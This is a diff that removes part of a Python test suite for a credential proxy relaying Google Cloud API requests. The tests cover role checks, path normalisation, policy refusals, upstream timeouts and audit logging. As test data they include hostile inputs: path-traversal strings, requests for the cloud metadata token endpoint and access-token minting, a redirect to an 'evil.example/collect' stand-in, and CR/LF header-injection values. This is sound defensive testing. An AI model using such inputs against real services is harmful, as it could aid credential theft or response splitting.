-        # answers () on a miss and the role check then admits everyone, so
-        # the table entry has to be spelled from the same constant the
-        # dispatch uses.
-        for path in (self.ALLOWED, credential_proxy.API_RELAY_PREFIX + "x"):
-            with self.subTest(path=path):
-                self.assertEqual(
-                    (credential_proxy.CALLER_ROLE_SHELL,),
-                    credential_proxy.required_roles(path),
-                )
-        self.assertEqual("/v1/gcp/", credential_proxy.API_RELAY_PREFIX)
-
-    def test_the_chat_gateway_is_refused_before_anything_is_read(self):
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED, token="chat-token")
-        self.assertEqual(403, status)
-        self.assertEqual("CALLER_ROLE_FORBIDDEN", payload["code"])
-        self.assertEqual([], self.upstream_requests)
-        self.assertFalse(any("api request_id=" in r.getMessage() for r in logs.records),
-                         "a caller the role table turns away never opens an api line")
-
-    # -- the GKE cluster routes (#3703): projected, shell only ------------
-
-    CLUSTER_GET = "/v1/gcp/container.googleapis.com/v1/projects/kagents-dev/locations/us-central1-a/clusters/seeded-a"
-    CLUSTER_LIST = "/v1/gcp/container.googleapis.com/v1/projects/kagents-dev/locations/-/clusters"
-    CREDENTIAL_MASTER_AUTH = {"clusterCaCertificate": "Q0E=", "fieldOne": "REDACTED-TEST-VALUE-1",
-                              "fieldTwo": "REDACTED-TEST-VALUE-2", "fieldThree": "REDACTED-TEST-VALUE-3",
-                              "fieldFour": "REDACTED-TEST-VALUE-4"}
-
-    def _cluster(self, name):
-        return {"name": name, "location": "us-central1-a", "status": "RUNNING", "id": "abc123",
-                "endpoint": "34.1.2.3", "masterAuth": dict(self.CREDENTIAL_MASTER_AUTH),
-                "nodePools": [{"name": "default-pool"}]}
-
-    def test_a_cluster_get_comes_back_projected_with_no_master_auth(self):
-        self.reply.update(body=json.dumps(self._cluster("seeded-a")).encode())
-        status, _, body = self._request(self.CLUSTER_GET)
-        self.assertEqual(200, status)
-        self.assertEqual({"name": "seeded-a", "location": "us-central1-a", "status": "RUNNING", "id": "abc123"},
-                         json.loads(body))
-        for secret in (b"REDACTED-TEST-VALUE", b"masterAuth"):
-            self.assertNotIn(secret, body)
-
-    def test_a_cluster_list_comes_back_projected_per_item_and_keeps_missing_zones(self):
-        self.reply.update(body=json.dumps({"clusters": [self._cluster("a"), self._cluster("b")],
-                                           "missingZones": ["us-east1-b"]}).encode())
-        status, _, body = self._request(self.CLUSTER_LIST)
-        self.assertEqual(200, status)
-        got = json.loads(body)
-        self.assertEqual(["a", "b"], [c["name"] for c in got["clusters"]])
-        self.assertEqual(["us-east1-b"], got["missingZones"])
-        for secret in (b"REDACTED-TEST-VALUE", b"masterAuth", b"34.1.2.3"):
-            self.assertNotIn(secret, body)
-
-    def test_a_cluster_answer_the_projection_cannot_read_is_502_not_relayed(self):
-        self.reply.update(body=b"[" + json.dumps(self.CREDENTIAL_MASTER_AUTH).encode() + b"]")
-        status, _, payload = self._json_request(self.CLUSTER_GET)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_UNEXPECTED", payload["code"])
-        self.assertNotIn("REDACTED-TEST-VALUE", json.dumps(payload))
-
-    def test_a_cluster_not_found_passes_through_for_the_reconcile_to_read(self):
-        not_found = b'{"error":{"code":404,"message":"Not found: cluster seeded-z","status":"NOT_FOUND"}}'
-        self.reply.update(status=404, body=not_found)
-        status, _, body = self._request(self.CLUSTER_GET)
-        self.assertEqual((404, not_found), (status, body))
-
-    def test_the_cluster_routes_refuse_the_chat_and_session_roles(self):
-        for path in (self.CLUSTER_GET, self.CLUSTER_LIST):
-            for role in (credential_proxy.CALLER_ROLE_CHAT, credential_proxy.CALLER_ROLE_SESSION):
-                with self.subTest(path=path, role=role):
-                    self.assertNotIn(role, credential_proxy.required_roles(path))
-            for token in ("chat-token", "session-token"):
-                with self.subTest(path=path, token=token):
-                    status, _, payload = self._json_request(path, token=token)
-                    self.assertEqual((403, "CALLER_ROLE_FORBIDDEN"), (status, payload["code"]))
-        self.assertEqual([], self.upstream_requests)
-
-    def test_an_unauthenticated_caller_is_401(self):
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            status, _, payload = self._json_request(self.ALLOWED, token=None)
-        self.assertEqual(401, status)
-        self.assertEqual([], self.upstream_requests)
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            status, _, _ = self._json_request(self.ALLOWED, token="forged")
-        self.assertEqual(401, status)
-        self.assertEqual([], self.upstream_requests)
-
-    # -- normal form -----------------------------------------------------
-
-    def test_a_path_not_in_normal_form_is_400_and_names_the_reason(self):
-        PATH, HOST, QUERY = "API_RELAY_BAD_PATH", "API_RELAY_BAD_HOST", "API_RELAY_BAD_QUERY"
-        cases = (
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/../other/timeSeries", PATH, "`..`"),
-            ("/v1/gcp/monitoring.googleapis.com/v3//projects/kagents-dev/timeSeries", PATH, "empty"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/./projects/kagents-dev/timeSeries", PATH, "`.`"),
-            ("/v1/gcp/monitoring.googleapis.com/v3%2Fprojects/kagents-dev/timeSeries", PATH, "percent-encoded slash"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries%2f", PATH, "percent-encoded slash"),
-            ("/v1/gcp/https://monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries", HOST, "scheme"),
-            ("/v1/gcp/monitoring.googleapis.com:443/v3/projects/kagents-dev/timeSeries", HOST, "port"),
-            ("/v1/gcp/user@monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries", HOST, "user info"),
-            ("/v1/gcp/Monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries", HOST, "lower-case"),
-            ("/v1/gcp/monitoring%2egoogleapis.com/v3/projects/kagents-dev/timeSeries", HOST, "encoding"),
-            ("/v1/gcp//v3/projects/kagents-dev/timeSeries", HOST, "no upstream host"),
-            ("/v1/gcp/", HOST, "no upstream host"),
-            ("/v1/gcp/monitoring.googleapis.com", PATH, "no API path"),
-            ("/v1/gcp/monitoring.googleapis.com/", PATH, "no API path"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?filter=%zz", QUERY, "percent-escapes"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?filter=a%2", QUERY, "percent-escapes"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a={b}", QUERY, "query characters"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a=\\b", QUERY, "query characters"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a=b|c", QUERY, "query characters"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a=%22b%22&c=\"d\"", QUERY, "query characters"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a=<b>", QUERY, "query characters"),
-            ("/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries?a=b^c", QUERY, "query characters"),
-        )
-        for path, code, reason in cases:
-            with self.subTest(path=path):
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, _, payload = self._json_request(path)
-                self.assertEqual(400, status)
-                self.assertEqual(code, payload["code"])
-                self.assertIn(reason, payload["error"])
-                self.assertEqual([], self.upstream_requests)
-                lines = [r.getMessage() for r in logs.records]
-                self.assertTrue(any(line.startswith("api request_id=") for line in lines))
-                rejected = [line for line in lines if line.startswith("api rejected request_id=")]
-                self.assertEqual(1, len(rejected))
-                self.assertIn(f" code={code} reason=", rejected[0])
-
-    def test_brackets_in_the_query_are_forwarded_byte_for_byte(self):
-        # `[` and `]` are RFC 3986 gen-delims, but http.client sends them raw
-        # and Google accepts them; the Managed Prometheus routes need them
-        # (`match[]=`, and `[5m]` in every range vector), and `requests` and
-        # `curl -g` leave them unquoted. An earlier shape refused them, which
-        # refused the routes.
-        prometheus = "/v1/gcp/monitoring.googleapis.com/v1/projects/kagents-dev/location/global/prometheus/api/v1"
-        for path, upstream_target in (
-            (f"{prometheus}/series?match[]=up&match[]=node_cpu_seconds_total",
-             "/v1/projects/kagents-dev/location/global/prometheus/api/v1/series?match[]=up&match[]=node_cpu_seconds_total"),
-            (f"{prometheus}/query?query=rate(container_cpu_usage_seconds_total[5m])",
-             "/v1/projects/kagents-dev/location/global/prometheus/api/v1/query?query=rate(container_cpu_usage_seconds_total[5m])"),
-            (f"{prometheus}/query?query=up[5m]",
-             "/v1/projects/kagents-dev/location/global/prometheus/api/v1/query?query=up[5m]"),
-            (f"{self.ALLOWED}?a=[b]", "/v3/projects/kagents-dev/timeSeries?a=[b]"),
-        ):
-            with self.subTest(path=path):
-                self.upstream_requests.clear()
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, _, _ = self._request(path)
-                self.assertEqual(200, status)
-                self.assertEqual([upstream_target], [p for p, _ in self.upstream_requests])
-                self.assertTrue(any(r.getMessage().startswith("api forwarded request_id=") for r in logs.records))
-
-    def test_a_query_byte_http_client_cannot_send_is_400_not_a_dropped_connection(self):
-        # http.client's own client side refuses these targets, so they go on
-        # the wire raw. Before the query check, a raw UTF-8 byte reached
-        # putrequest as UnicodeEncodeError -- a ValueError neither except
-        # clause caught -- and the caller read zero bytes while the log held a
-        # request line with no verdict; a DEL reached it as InvalidURL and was
-        # misreported as an unreachable upstream.
-        allowed = self.ALLOWED.encode()
-        for suffix in (b"?filter=caf\xc3\xa9", b"?filter=\xff", b"?filter=a\x7fb", b"?filter=a\x01b"):
-            with self.subTest(suffix=suffix):
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, headers, body = self._raw(allowed + suffix)
-                self.assertEqual(400, status)
-                payload = json.loads(body)
-                self.assertEqual("API_RELAY_BAD_QUERY", payload["code"])
-                self.assertEqual([], self.upstream_requests)
-                self.assertEqual([], self.relay.hosts)
-                lines = [r.getMessage() for r in logs.records]
-                self.assertTrue(any(line.startswith("api rejected request_id=") and "code=API_RELAY_BAD_QUERY" in line
-                                    for line in lines))
-
-    def test_a_value_error_from_the_upstream_request_line_is_still_a_400(self):
-        # The second line of defence: if a target ever reaches fetch that
-        # http.client will not send, the answer is the same 400, not a
-        # traceback on the server and a reset on the client.
-        def raising_fetch(host, target, authorization):
-            raise UnicodeEncodeError("ascii", "\xe9", 0, 1, "ordinal not in range(128)")
-
-        self.relay.fetch = raising_fetch
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(400, status)
-        self.assertEqual("API_RELAY_BAD_QUERY", payload["code"])
-        self.assertTrue(any("api rejected request_id=" in r.getMessage() and "reason=UnicodeEncodeError" in r.getMessage()
-                            for r in logs.records))
-
-        def raising_invalid_url(host, target, authorization):
-            raise http.client.InvalidURL("URL can't contain control characters")
-
-        self.relay.fetch = raising_invalid_url
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(400, status)
-        self.assertEqual("API_RELAY_BAD_QUERY", payload["code"])
-
-    # -- the policy, over the wire ---------------------------------------
-
-    def test_a_policy_refusal_is_403_in_the_exec_shape_with_its_audit_line(self):
-        cases = (
-            ("GET", "/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/alertPolicies", "gcp.api.path"),
-            ("GET", "/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries/x", "gcp.api.path"),
-            ("GET", "/v1/gcp/iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/x:generateAccessToken",
-             "gcp.api.host-refused"),
-            ("GET", "/v1/gcp/metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
-             "gcp.api.host-refused"),
-            ("GET", "/v1/gcp/logging.googleapis.com/v2/entries", "gcp.api.path"),
-            ("GET", "/v1/gcp/logging.googleapis.com/v2/entries:list", "gcp.api.path"),
-            ("POST", "/v1/gcp/logging.googleapis.com/v2/entries:write", "gcp.api.method"),
-            ("POST", "/v1/gcp/logging.googleapis.com/v2/projects/kagents-dev/sinks", "gcp.api.method"),
-            ("GET", "/v1/gcp/evil.example.com/anything", "gcp.api.host"),
-            ("POST", self.ALLOWED, "gcp.api.method"),
-            ("POST", "/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries:query", "gcp.api.method"),
-        )
-        for method, path, rule in cases:
-            with self.subTest(method=method, path=path):
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, _, payload = self._json_request(path, method=method)
-                self.assertEqual(403, status)
-                self.assertEqual(
-                    {"status": "blocked", "code": "SECURITY_POLICY_BLOCKED", "rule": rule},
-                    {key: payload[key] for key in ("status", "code", "rule")},
-                )
-                self.assertTrue(payload["message"])
-                self.assertEqual([], self.upstream_requests)
-                self.assertEqual([], self.relay.hosts, "a refused request never opens a connection")
-                lines = [r.getMessage() for r in logs.records]
-                self.assertTrue(any(line.startswith("api request_id=") for line in lines))
-                blocked = [line for line in lines if line.startswith("api blocked request_id=")]
-                self.assertEqual(1, len(blocked))
-                self.assertTrue(blocked[0].endswith(f" rule={rule}"), blocked[0])
-
-    def test_a_refused_post_with_a_large_body_still_receives_its_403(self):
-        # A body larger than the socket buffers is still being written when
-        # the handler answers; closing on it sends a reset that swallows the
-        # response unless the body is drained first.
-        body = b"x" * _BODY_LARGER_THAN_SOCKET_BUFFERS
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            status, _, payload = self._json_request(
-                self.ALLOWED, method="POST", body=body,
-                headers={"Content-Type": "application/json"},
-            )
-        self.assertEqual(403, status)
-        self.assertEqual("gcp.api.method", payload["rule"])
-        self.assertEqual([], self.upstream_requests)
-
-    # -- the upstream misbehaving ----------------------------------------
-
-    def test_a_body_one_byte_over_the_cap_is_502(self):
-        cap = 4096
-        with mock.patch.object(credential_proxy, "API_RELAY_MAX_RESPONSE_BYTES", cap):
-            self.reply.update(body=b"x" * (cap + 1))
-            with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-                status, _, payload = self._json_request(self.ALLOWED)
-            self.assertEqual(502, status)
-            self.assertEqual("UPSTREAM_RESPONSE_TOO_LARGE", payload["code"])
-            self.assertIn("pageSize", payload["error"])
-            self.assertTrue(any("api response too large request_id=" in r.getMessage() for r in logs.records))
-
-            self.reply.update(body=b"x" * cap)
-            status, _, body = self._request(self.ALLOWED)
-            self.assertEqual(200, status)
-            self.assertEqual(cap, len(body), "a body exactly at the cap passes")
-
-    def test_a_redirect_is_not_followed(self):
-        self.reply.update(status=302, content_type="text/html", body=b"",
-                          headers={"Location": "https://evil.example/collect"})
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, headers, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_REDIRECTED", payload["code"])
-        self.assertNotIn("Location", headers)
-        self.assertEqual(1, len(self.upstream_requests), "one request, no follow")
-        self.assertEqual(["monitoring.googleapis.com"], self.relay.hosts)
-        self.assertTrue(any("api redirect refused request_id=" in r.getMessage() and "status=302" in r.getMessage()
-                            for r in logs.records))
-
-    def test_an_upstream_that_outlives_the_deadline_is_504(self):
-        self.reply.update(delay=2.0)
-        with mock.patch.object(credential_proxy, "API_RELAY_DEADLINE_S", 0.3):
-            started = time.monotonic()
-            with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-                status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(504, status)
-        self.assertEqual("UPSTREAM_TIMEOUT", payload["code"])
-        self.assertLess(time.monotonic() - started, 1.5, "the deadline, not the upstream, ended the wait")
-        self.assertTrue(any("api upstream timeout request_id=" in r.getMessage() for r in logs.records))
-        self.assertEqual("failed", self._audits(logs)[-1]["status"])
-
-    def test_a_connect_that_hangs_is_502_naming_the_connect_timeout(self):
-        # A dropped SYN raises TimeoutError from connect() after the connect
-        # timeout. That is "unreachable", not the read deadline, and the log
-        # names the timeout that fired.
-        class HangingConnection(http.client.HTTPConnection):
-            def connect(self):
-                raise TimeoutError("timed out")
-
-        self.relay.connection = lambda host: HangingConnection("127.0.0.1", self.relay.port, timeout=1)
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_UNAVAILABLE", payload["code"])
-        connect_lines = [r.getMessage() for r in logs.records
-                         if r.getMessage().startswith("api upstream connect timeout request_id=")]
-        self.assertEqual(1, len(connect_lines))
-        self.assertIn(f"connect_timeout_s={credential_proxy.API_RELAY_CONNECT_TIMEOUT_S}", connect_lines[0])
-        self.assertFalse(any("deadline_s=" in r.getMessage() for r in logs.records))
-        self.assertEqual("failed", self._audits(logs)[-1]["status"])
-
-    def test_a_trickling_upstream_is_cut_at_the_deadline_not_at_the_end_of_the_body(self):
-        # Ten pieces, 0.2 s apart: two seconds of body. With read(n) each
-        # recv re-armed the socket timeout, so the whole body arrived and the
-        # deadline never fired; with read1 the deadline is checked per recv.
-        pieces = [b"x" * 1024] * 10
-        self.reply.update(body=b"".join(pieces), trickle=(pieces, 0.2))
-        with mock.patch.object(credential_proxy, "API_RELAY_DEADLINE_S", 0.5):
-            started = time.monotonic()
-            with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-                status, _, payload = self._json_request(self.ALLOWED)
-            elapsed = time.monotonic() - started
-        self.assertEqual(504, status)
-        self.assertEqual("UPSTREAM_TIMEOUT", payload["code"])
-        self.assertLess(elapsed, 1.2, f"answered after {elapsed:.2f}s; the deadline was 0.5s")
-
-    def test_a_tls_verification_failure_is_502_not_a_400(self):
-        # ssl.SSLCertVerificationError is a ValueError as well as an SSLError,
-        # so a belt clause written for ValueError answered a broken CA bundle
-        # or a TLS-intercepting egress as a bad query. It is the upstream's
-        # fault and is answered as one.
-        class UnverifiableConnection(http.client.HTTPConnection):
-            def connect(self):
-                raise ssl.SSLCertVerificationError(1, "certificate verify failed")
-
-        self.relay.connection = lambda host: UnverifiableConnection("127.0.0.1", self.relay.port, timeout=1)
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_UNAVAILABLE", payload["code"])
-        verdicts = [r.getMessage() for r in logs.records if r.getMessage().startswith("api upstream unreachable")]
-        self.assertEqual(1, len(verdicts))
-        self.assertIn("type=SSLCertVerificationError", verdicts[0])
-        self.assertFalse(any("API_RELAY_BAD_QUERY" in r.getMessage() for r in logs.records))
-
-    def test_a_target_putrequest_will_not_send_is_still_a_400_at_the_connection(self):
-        # The belt path, pinned at the level it protects: putrequest refusing
-        # the target, after a successful connect.
-        class RefusingConnection(http.client.HTTPConnection):
-            def putrequest(self, method, url, **kwargs):
-                raise UnicodeEncodeError("ascii", "\xe9", 0, 1, "ordinal not in range(128)")
-
-        self.relay.connection = lambda host: RefusingConnection("127.0.0.1", self.relay.port, timeout=1)
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(400, status)
-        self.assertEqual("API_RELAY_BAD_QUERY", payload["code"])
-        self.assertTrue(any("reason=UnicodeEncodeError" in r.getMessage() for r in logs.records))
-        self.assertEqual("rejected", self._audits(logs)[-1]["status"])
-
-    def test_an_upstream_that_closes_short_of_its_content_length_is_502(self):
-        # read1 returns b"" on an early EOF without raising for a
-        # Content-Length-framed body; without the owed-bytes check a page cut
-        # short relayed as a well-framed 200.
-        body = b'{"timeSeries":[' + b"x" * 4096 + b"]}"
-        self.reply.update(body=body, truncate_to=1000)
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_TRUNCATED", payload["code"])
-        self.assertNotIn("timeSeries", json.dumps(payload), "none of the partial body is relayed")
-        lines = [r.getMessage() for r in logs.records if r.getMessage().startswith("api ")]
-        self.assertEqual(2, len(lines), lines)
-        self.assertTrue(lines[1].startswith("api upstream truncated request_id="), lines[1])
-        self.assertIn(f" received=1000 expected={len(body)}", lines[1])
-        self.assertFalse(any(line.startswith("api forwarded") for line in lines))
-        self.assertEqual(["started", "failed"], [a["status"] for a in self._audits(logs)])
-
-    def test_an_unreachable_upstream_is_502(self):
-        # Point the relay at a port nothing listens on.
-        spare = ThreadingHTTPServer(("127.0.0.1", 0), BaseHTTPRequestHandler)
-        self.relay.port = spare.server_address[1]
-        spare.server_close()
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual("UPSTREAM_UNAVAILABLE", payload["code"])
-        self.assertTrue(any("api upstream unreachable request_id=" in r.getMessage() for r in logs.records))
-
-    # -- the broker's own side -------------------------------------------
-
-    def test_no_relay_armed_is_503_after_the_policy_has_answered(self):
-        CredentialProxyHandler.api_relay = None
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(503, status)
-        self.assertEqual("API_RELAY_DISABLED", payload["code"])
-        lines = [r.getMessage() for r in logs.records if r.getMessage().startswith("api ")]
-        self.assertEqual(2, len(lines), lines)
-        self.assertTrue(lines[0].startswith("api request_id="))
-        self.assertTrue(lines[1].startswith("api disabled request_id="), lines[1])
-        self.assertTrue(lines[1].endswith(" rule=gcp.api.monitoring.timeseries-list"))
-        # The policy still answers first: a refusal reads as a refusal, not an outage.
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            status, _, payload = self._json_request("/v1/gcp/compute.googleapis.com/compute/v1/projects/p/regions")
-        self.assertEqual(403, status)
-        self.assertEqual("gcp.api.host", payload["rule"])
-
-    def test_a_relayed_content_type_cannot_split_the_response(self):
-        # The one upstream header the relay re-emits is upstream text, so it
-        # gets the same CR/LF strip the agent API proxy gives every header.
-        def injecting_fetch(host, target, authorization):
-            return credential_proxy.ApiRelayResponse(
-                200, "application/json\r\nX-Injected: 1\r\nSet-Cookie: a=b", b"{}"
-            )
-
-        self.relay.fetch = injecting_fetch
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO"):
-            status, headers, body = self._request(self.ALLOWED)
-        self.assertEqual(200, status)
-        self.assertEqual(b"{}", body)
-        self.assertNotIn("X-Injected", headers)
-        self.assertNotIn("Set-Cookie", headers)
-        self.assertEqual("application/jsonX-Injected: 1Set-Cookie: a=b", headers["Content-Type"])
-
-    def test_the_tls_context_is_built_once_per_relay(self):
-        relay = credential_proxy.GoogleApiRelay()
-        first = relay.connection("monitoring.googleapis.com")
-        second = relay.connection("monitoring.googleapis.com")
-        self.assertIs(first._context, second._context)
-
-    def test_a_credential_the_broker_cannot_obtain_is_503_and_names_only_the_type(self):
-        def failing():
-            raise RuntimeError("could not read /var/run/secrets/tokens/gcp-ksa/token")
-
-        self.relay.authorization_header = failing
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, _, payload = self._json_request(self.ALLOWED)
-        self.assertEqual(503, status)
-        self.assertEqual("RELAY_CREDENTIAL_UNAVAILABLE", payload["code"])
-        self.assertEqual([], self.upstream_requests)
-        joined = "\n".join(r.getMessage() for r in logs.records)
-        self.assertIn("api credential unavailable request_id=", joined)
-        self.assertIn("type=RuntimeError", joined)
-        self.assertNotIn("/var/run/secrets", joined)
-
-    # -- the tool-execution audit records --------------------------------
-
-    @staticmethod
-    def _audits(logs):
-        """The tool-execution audit mapping of each record that carries one, in order."""
-        mappings = [getattr(record, credential_proxy.AUDIT_EXTRA_KEY, None) for record in logs.records]
-        return [m for m in mappings if m and m.get("event_type") == credential_proxy.TOOL_EXECUTION_AUDIT_EVENT]
-
-    def test_a_forwarded_read_leaves_a_started_and_a_completed_audit_record(self):
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, _ = self._request(self.ALLOWED + "?filter=metric.type%3D%22secret-metric%22")
-        self.assertEqual(200, status)
-        started, completed = self._audits(logs)
-        shared = {
-            "event_type": "tool_execution_audit",
-            "request_id": started["request_id"],
-            "principal": self.CALLER,
-            "tool": "gcp-api",
-            "subcommand": "monitoring",
-            "broker_tier": credential_proxy.BROKER_TIER_STATEFUL,
-            "class": credential_proxy.CLASS_INTERACTIVE,
-            "broker_pod": self.BROKER_POD,
-        }
-        self.assertEqual({**shared, "status": "started"}, started)
-        self.assertEqual(200, completed.pop("upstream_status"))
-        self.assertGreaterEqual(completed.pop("duration_ms"), 0)
-        self.assertEqual({**shared, "status": "completed"}, completed)
-        self.assertTrue(started["request_id"])
-        # Identifiers and outcomes only: nothing of the path or the query.
-        text = json.dumps(self._audits(logs))
-        self.assertNotIn("kagents-dev", text)
-        self.assertNotIn("secret-metric", text)
-
-    def test_an_upstream_refusal_is_a_completed_record_with_the_upstreams_status(self):
-        self.reply.update(status=403, body=b'{"error":{"code":403}}')
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, _ = self._request(self.ALLOWED)
-        self.assertEqual(403, status)
-        completed = self._audits(logs)[-1]
-        self.assertEqual(("completed", 403), (completed["status"], completed["upstream_status"]))
-
-    def test_every_refusal_is_a_blocked_audit_record_naming_the_rule(self):
-        cases = (
-            ("GET", "/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/alertPolicies", "gcp.api.path", "monitoring"),
-            ("POST", self.ALLOWED, "gcp.api.method", "monitoring"),
-            ("GET", "/v1/gcp/iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/x:generateAccessToken",
-             "gcp.api.host-refused", "other"),
-            ("GET", "/v1/gcp/evil.example.com/anything", "gcp.api.host", "other"),
-        )
-        for method, path, rule, subcommand in cases:
-            with self.subTest(method=method, path=path):
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, _, _ = self._request(path, method=method)
-                self.assertEqual(403, status)
-                started, blocked = self._audits(logs)
-                self.assertEqual("started", started["status"])
-                self.assertEqual(("blocked", rule), (blocked["status"], blocked["rule"]))
-                self.assertEqual(started["request_id"], blocked["request_id"])
-                for record in (started, blocked):
-                    self.assertEqual(("gcp-api", subcommand), (record["tool"], record["subcommand"]))
-                    self.assertNotIn("duration_ms", record)
-                    self.assertNotIn("upstream_status", record)
-
-    def test_an_excluded_clusters_check_is_a_blocked_audit_record(self):
-        self._exclude("acme-prod", "us-central1", "secret-cluster")
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, _ = self._request(self.EXCLUDABLE_GET.format(name="secret-cluster"), headers=self.CHECK_HEADERS)
-        self.assertEqual(403, status)
-        blocked = self._audits(logs)[-1]
-        self.assertEqual(
-            ("blocked", scope_exclude.RULE_EXCLUDED_CLUSTER, "container"),
-            (blocked["status"], blocked["rule"], blocked["subcommand"]),
-        )
-
-    def test_a_request_not_in_normal_form_is_a_rejected_audit_record(self):
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, _ = self._request("/v1/gcp/monitoring.googleapis.com/v3/projects/../timeSeries")
-        self.assertEqual(400, status)
-        self.assertEqual(["started", "rejected"], [a["status"] for a in self._audits(logs)])
-
-    def test_each_broker_or_upstream_failure_is_a_failed_audit_record(self):
-        def no_relay():
-            CredentialProxyHandler.api_relay = None
-
-        def no_credential():
-            def failing():
-                raise RuntimeError("no credential")
-
-            self.relay.authorization_header = failing
-
-        def unreachable():
-            spare = ThreadingHTTPServer(("127.0.0.1", 0), BaseHTTPRequestHandler)
-            self.relay.port = spare.server_address[1]
-            spare.server_close()
-
-        def redirect():
-            self.reply.update(status=302, content_type="text/html", body=b"",
-                              headers={"Location": "https://evil.example/collect"})
-
-        def unprojectable():
-            self.reply.update(body=b"not json")
-
-        cluster_get = self.EXCLUDABLE_GET.format(name="some-cluster")
-        cases = (
-            ("no relay", no_relay, self.ALLOWED, 503, False),
-            ("no credential", no_credential, self.ALLOWED, 503, False),
-            ("unreachable", unreachable, self.ALLOWED, 502, False),
-            ("redirect", redirect, self.ALLOWED, 502, True),
-            ("unprojectable", unprojectable, cluster_get, 502, True),
-        )
-        for name, arrange, path, expected, timed in cases:
-            with self.subTest(name):
-                arrange()
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    status, _, _ = self._request(path)
-                self.assertEqual(expected, status)
-                audits = self._audits(logs)
-                self.assertEqual(["started", "failed"], [a["status"] for a in audits])
-                self.assertEqual(timed, "duration_ms" in audits[-1])
-                self.assertNotIn("upstream_status", audits[-1])
-                # Each case leaves the handler as the next one expects it.
-                CredentialProxyHandler.api_relay = self.relay
-                self.relay.__dict__.pop("authorization_header", None)
-                self.relay.port = self.upstream.server_address[1]
-                self.reply.update(status=200, content_type="application/json; charset=UTF-8",
-                                  body=b'{"timeSeries":[]}', headers={})
-
-    def test_a_response_over_the_cap_is_a_failed_audit_record(self):
-        cap = 4096
-        with mock.patch.object(credential_proxy, "API_RELAY_MAX_RESPONSE_BYTES", cap):
-            self.reply.update(body=b"x" * (cap + 1))
-            with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                status, _, _ = self._request(self.ALLOWED)
-        self.assertEqual(502, status)
-        self.assertEqual(["started", "failed"], [a["status"] for a in self._audits(logs)])
-
-    def test_an_exec_tier_broker_and_a_pod_bound_caller_are_named_in_the_record(self):
-        self.addCleanup(
